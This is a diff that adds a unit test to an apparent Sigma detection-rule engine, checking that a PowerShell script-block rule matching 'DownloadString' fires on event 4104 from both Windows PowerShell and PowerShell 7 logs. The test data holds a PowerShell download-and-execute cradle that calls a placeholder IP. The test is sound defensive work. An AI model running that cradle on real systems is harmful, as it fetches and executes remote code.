@@ -92,6 +92,25 @@ class Matching(unittest.TestCase):
         self.assertFalse(r.matches(ev(1, {**sysmon.data, "CommandLine": "certutil -hashfile a"})))
         self.assertFalse(r.matches(ev(3, sysmon.data)))                  # a network event is another category
 
+    def test_ps_script_covers_powershell7(self):
+        # synthetic: PowerShell 7 logs 4104 to PowerShellCore/Operational with the same fields, per its manifest
+        r = rule("""
+title: PS Script
+id: 11111111-2222-3333-4444-666666666666
+logsource:
+    category: ps_script
+    product: windows
+detection:
+    selection:
+        ScriptBlockText|contains: 'DownloadString'
+    condition: selection
+level: high
+""")
+        data = {"ScriptBlockText": "IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.50/s')"}
+        self.assertTrue(r.matches(ev(4104, data, "Microsoft-Windows-PowerShell/Operational", "Microsoft-Windows-PowerShell")))
+        self.assertTrue(r.matches(ev(4104, data, "PowerShellCore/Operational", "PowerShellCore")))
+        self.assertFalse(r.matches(ev(4103, data, "PowerShellCore/Operational", "PowerShellCore")))
+
     def test_condition_grammar(self):
         r = rule("""
 title: grammar
